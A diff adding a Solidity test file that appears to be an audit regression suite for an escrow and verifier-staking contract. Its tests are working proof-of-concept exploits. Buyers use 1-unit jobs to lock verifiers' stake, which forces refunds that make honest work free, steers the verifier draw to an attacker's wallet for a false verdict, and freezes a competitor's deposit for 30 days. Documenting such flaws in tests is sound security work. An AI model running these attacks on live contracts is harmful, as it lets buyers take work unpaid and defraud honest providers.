@@ -1,0 +1,156 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+// Sweep 2026-12-12 (REPORT ONLY, no source change): stake-lock griefing.
+// createJob locks the provider's dispute deposit (registry.lock) without the provider's consent, for a job of ANY size
+// (amount = 1 unit). Each 1-unit job locks max(providerDisputeStake, fee) = 1 USDC of the target's free stake until it is
+// refunded (deadline = now + 1 s). The escrow then judges verifier eligibility on LIVE free stake, both in challenge()
+// (hasVerifiers -> _noVerifier refund) and in assignVerifier() (drawVerifier, after the seed is public).
+import {AuditRegression} from "./AuditRegression.t.sol";
+import {EscrowBase} from "../src/EscrowBase.sol";
+
+contract SweepStakeLockOrig is AuditRegression {
+    address h1 = address(0x1111);
+    address h2 = address(0x2222);
+    address h3 = address(0x3333);
+    address s1 = address(0x5555); // attacker-controlled (aged, staked) verifier wallet
+
+    function _lockFree(address target, uint256 below) internal returns (uint256 n, uint256[] memory ids) {
+        ids = new uint256[](200);
+        while (reg.freeStake(target) >= below) {
+            vm.prank(buyer);
+            uint256 id = esc.createJob(target, 1, T + 1, keccak256(abi.encode("lock", target, n)), CAP_CPU, false);
+            assertTrue(esc.disputable(id), "1-unit job is disputable and locks the target's stake");
+            ids[n++] = id;
+        }
+    }
+
+    function _refundAll(uint256[] memory ids, uint256 n) internal {
+        for (uint256 i = 0; i < n; i++) esc.refund(ids[i]);
+    }
+
+    /// Free work: buyer gets an honest result, locks every eligible verifier's free stake below the job's cover with
+    /// 1-unit jobs, then challenges: hasVerifiers() is false -> _noVerifier -> full refund, no bond, provider unpaid.
+    function test_SWEEP_C1_stake_lock_forces_noVerifier_refund_free_work() public {
+        _strict();
+        _reg(h1, hex"00240801122011", uint256(1) << CAP_CPU, 50e6);
+        _reg(h2, hex"00240801122022", uint256(1) << CAP_CPU, 50e6);
+        _age();
+        uint256 b0 = usdc.balanceOf(buyer);
+        uint256 p0 = usdc.balanceOf(provider);
+        uint256 id = _job(20e6, CAP_CPU); // cover = 20 + 2 x 2 = 24 USDC
+        assertTrue(esc.disputable(id), "job hired with dispute protection");
+        _commit(id); // honest result; the buyer now has the work
+        (uint256 n1, uint256[] memory a) = _lockFree(h1, 44e6);
+        (uint256 n2, uint256[] memory b) = _lockFree(h2, 44e6);
+        vm.prank(buyer);
+        esc.challenge(id);
+        assertTrue(_status(id) == EscrowBase.JobStatus.Resolved, "challenge resolved at once");
+        T += 2;
+        vm.warp(T);
+        _refundAll(a, n1);
+        _refundAll(b, n2);
+        assertEq(usdc.balanceOf(buyer), b0, "SWEEP-C1 CONFIRMED: buyer ends with every cent back (work was free)");
+        assertEq(usdc.balanceOf(provider), p0, "SWEEP-C1 CONFIRMED: honest provider got nothing");
+        assertEq(n1 + n2, 14, "14 one-unit jobs (gas only) were enough");
+        assertEq(reg.locked(h1) + reg.locked(h2), 0, "all locks gone again after the refunds");
+    }
+
+    /// Draw steering: after the challenge block's hash is public, the buyer re-computes the draw, locks the free
+    /// stake of every honest verifier the draw would pick before its own wallet, then calls assignVerifier itself.
+    function test_SWEEP_C2_stake_lock_steers_verifier_draw_to_attacker() public {
+        _strict();
+        _reg(h1, hex"00240801122011", uint256(1) << CAP_CPU, 50e6);
+        _reg(h2, hex"00240801122022", uint256(1) << CAP_CPU, 50e6);
+        _reg(h3, hex"00240801122033", uint256(1) << CAP_CPU, 50e6);
+        _reg(s1, hex"00240801122055", uint256(1) << CAP_CPU, 50e6);
+        _age();
+        uint256 id = _job(20e6, CAP_CPU);
+        _commit(id);
+        uint256 b0 = usdc.balanceOf(buyer);
+        uint256 s0 = usdc.balanceOf(s1) + reg.stakeOf(s1);
+        vm.prank(buyer);
+        esc.challenge(id);
+        (,,, uint128 bond, uint64 seedBlock, uint64 challengedAt, uint32 poolN,) = esc.challenges(id);
+        vm.roll(vm.getBlockNumber() + 1);
+        bytes32 seed = keccak256(abi.encode(blockhash(seedBlock), id, uint8(1)));
+        uint256 locks;
+        uint256[] memory all = new uint256[](200);
+        for (uint256 guard = 0; guard < 4; guard++) {
+            address w = reg.drawVerifier(seed, poolN, CAP_CPU, [buyer, provider, address(0), address(0)], challengedAt, 44e6);
+            if (w == s1) break;
+            (uint256 n, uint256[] memory ids) = _lockFree(w, 44e6);
+            for (uint256 i = 0; i < n; i++) all[locks++] = ids[i];
+        }
+        esc.assignVerifier(id); // anyone may call it
+        assertTrue(_verifierOf(id) == s1, "SWEEP-C2 CONFIRMED: the attacker's verifier was drawn");
+        vm.prank(s1);
+        esc.submitVerdict(id, false, bytes32(0)); // false "provider wrong"
+        T += 2;
+        vm.warp(T);
+        for (uint256 i = 0; i < locks; i++) esc.refund(all[i]);
+        assertEq(usdc.balanceOf(buyer), b0 + 20e6, "buyer: job amount and bond back (paid nothing for the honest work)");
+        assertTrue(usdc.balanceOf(s1) + reg.stakeOf(s1) > s0, "attacker verifier also collects the fee from the provider's deposit");
+        bond;
+    }
+
+    /// Side effect: anyone can freeze a provider's free stake (no unstake, no disputable jobs, no verifier duty) for up to
+    /// 30 days per lock job at 1 unit each; only the target's own refund() calls (its gas) undo it.
+    function test_SWEEP_C3_anyone_can_lock_a_competitors_stake_for_30_days() public {
+        _strict();
+        _reg(h1, hex"00240801122011", uint256(1) << CAP_CPU, 50e6);
+        _reg(h2, hex"00240801122022", uint256(1) << CAP_CPU, 50e6);
+        _age();
+        for (uint256 i = 0; i < 10; i++) {
+            vm.prank(buyer);
+            esc.createJob(provider, 1, T + 30 days, keccak256(abi.encode("freeze", i)), CAP_CPU, false);
+        }
+        assertEq(reg.freeStake(provider), 0, "SWEEP-C3: provider's whole 10 USDC deposit locked for 30 days for 10 units");
+        vm.prank(provider);
+        vm.expectRevert(bytes("stake locked by open jobs"));
+        reg.requestUnstake(1e6);
+        vm.prank(buyer);
+        uint256 real = esc.createJob(provider, 5e6, T + 600, keccak256("real"), CAP_CPU, false);
+        assertTrue(!esc.disputable(real), "SWEEP-C3: the provider's real jobs are no longer disputable (buyers skip it)");
+    }
+
+    /// Same attack, on a dispute whose fair draw is an honest verifier (the original PoC's job happened to draw s1 fairly).
+    function test_SWEEP_C2_honest_first_draw_is_steered() public {
+        _strict();
+        _reg(h1, hex"00240801122011", uint256(1) << CAP_CPU, 50e6);
+        _reg(h2, hex"00240801122022", uint256(1) << CAP_CPU, 50e6);
+        _reg(h3, hex"00240801122033", uint256(1) << CAP_CPU, 50e6);
+        _reg(s1, hex"00240801122055", uint256(1) << CAP_CPU, 50e6);
+        _age();
+        uint256 id;
+        bytes32 seed;
+        uint64 challengedAt;
+        uint32 poolN;
+        uint256 cover = 2 * 1e6 + 2 * esc.bondFor(buyer, 1e6);
+        for (uint256 k = 0; k < 12; k++) {
+            id = _job(1e6, CAP_CPU);
+            _commit(id);
+            vm.prank(buyer);
+            esc.challenge(id);
+            uint64 seedBlock;
+            (,,,, seedBlock, challengedAt, poolN,) = esc.challenges(id);
+            vm.roll(vm.getBlockNumber() + 1);
+            seed = keccak256(abi.encode(blockhash(seedBlock), id, uint8(1)));
+            address w0 = reg.drawVerifier(seed, poolN, CAP_CPU, [buyer, provider, address(0), address(0)], challengedAt, cover);
+            if (w0 != s1 && w0 != address(0)) break;
+            esc.assignVerifier(id);
+            address v0 = _verifierOf(id);
+            vm.prank(v0);
+            esc.submitVerdict(id, true, bytes32(0));
+            T += 30 days;
+            vm.warp(T);
+        }
+        for (uint256 guard = 0; guard < 4; guard++) {
+            address w = reg.drawVerifier(seed, poolN, CAP_CPU, [buyer, provider, address(0), address(0)], challengedAt, cover);
+            if (w == s1) break;
+            _lockFree(w, cover);
+        }
+        esc.assignVerifier(id);
+        assertTrue(_verifierOf(id) == s1, "SWEEP-C2 CONFIRMED: the attacker's verifier was drawn");
+    }
+}
